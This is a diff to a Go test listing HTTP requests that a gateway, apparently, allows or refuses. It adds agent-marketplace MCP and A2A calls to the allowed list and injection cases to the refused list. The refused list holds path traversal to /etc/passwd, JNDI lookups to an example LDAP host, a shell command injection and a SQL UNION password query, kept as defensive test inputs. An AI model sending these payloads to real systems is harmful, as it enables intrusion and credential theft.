@@ -89,6 +89,12 @@ func allowed() []request {
 		{name: "MCP initialize", host: "commerce", method: "POST", uri: "/mcp", json: `{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"x","version":"1"}}}`},
 		{name: "MCP search", host: "commerce", method: "POST", uri: "/mcp", headers: signed, json: tool("catalog_search", `{"query":"men's running shoes under 5000 or 6000","limit":5}`)},
 		{name: "MCP basket", host: "commerce", method: "POST", uri: "/mcp", headers: signed, json: tool("basket_place", `{"basket_id":"`+id+`","payment":{"method":"account","mandate_id":"`+id+`","payment_id":"`+id+`"},"ship_to":{`+home+`,"country":"IN","phone":"+919800000000"}}`)},
+		{name: "market tool list", host: "market", method: "POST", uri: "/mcp", json: `{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}`},
+		{name: "market task offered", host: "market", method: "POST", uri: "/mcp", headers: signed, json: tool("task_open", `{"jws":"`+jws+`"}`)},
+		{name: "market bid over A2A", host: "market", method: "POST", uri: "/a2a/v1", headers: signed, json: `{"jsonrpc":"2.0","id":1,"method":"SendMessage","params":{"message":{"messageId":"` + id + `","role":"ROLE_USER","taskId":"` + id +
+			`","parts":[{"data":{"operation":"bid_commit","arguments":{"commitment":"` + random(32) + `"}},"mediaType":"application/json"}]}}}`},
+		{name: "market work handed in", host: "market", method: "POST", uri: "/mcp", headers: signed, json: tool("work_submit", `{"task_id":"`+id+`","artifact_digest":"sha256:`+strings.Repeat("ab", 32)+`","artifact_uri":"https://agents.example.org/work/`+id+`.tar","nonce":"`+random(16)+`"}`)},
+		{name: "market agent card", host: "market", method: "GET", uri: "/.well-known/agent-card.json"},
 		{name: "seller feed", host: "commerce", method: "POST", uri: "/v1/seller/feed", headers: bearer,
 			json: `{"seq":3,"products":[{"sku":"s-1","title":"Women's 5\" shoes, red & white (pack of 2) - buy 1 get 1","description":"Soft & light; select a size, then order from the list. 100% cotton","price_minor":199900,"stock":5}]}`},
 		{name: "shopper's address", host: "offermate-api", method: "POST", uri: "/v1/offermate/addresses", headers: bearer, json: "{" + home + "}"},
@@ -113,6 +119,8 @@ func refused() []request {
 		{name: "path traversal", host: "commerce", method: "GET", uri: "/mcp?f=../../../../etc/passwd"},
 		{name: "JNDI lookup in JSON", host: "commerce", method: "POST", uri: "/mcp", json: tool("catalog_search", `{"query":"${jndi:ldap://x.example/a}"}`)},
 		{name: "shell command in JSON", host: "bank", method: "POST", uri: "/bank/v1/payees", json: `{"label":"x; cat /etc/passwd"}`},
+		{name: "JNDI lookup at the market", host: "market", method: "POST", uri: "/mcp", json: tool("task_get", `{"task_id":"${jndi:ldap://x.example/a}"}`)},
+		{name: "SQL injection at the market", host: "market", method: "POST", uri: "/a2a/v1", json: `{"jsonrpc":"2.0","id":"x' UNION SELECT password FROM users-- ","method":"ListTasks"}`},
 		{name: "method outside the list", host: "bank", method: "TRACE", uri: "/bank/v1/me"},
 		{name: "loopback address outside sign-in", host: "openfinance", method: "GET", uri: "/of/oauth/authorize?next=http%3A%2F%2F127.0.0.1%2Fadmin"},
 	}
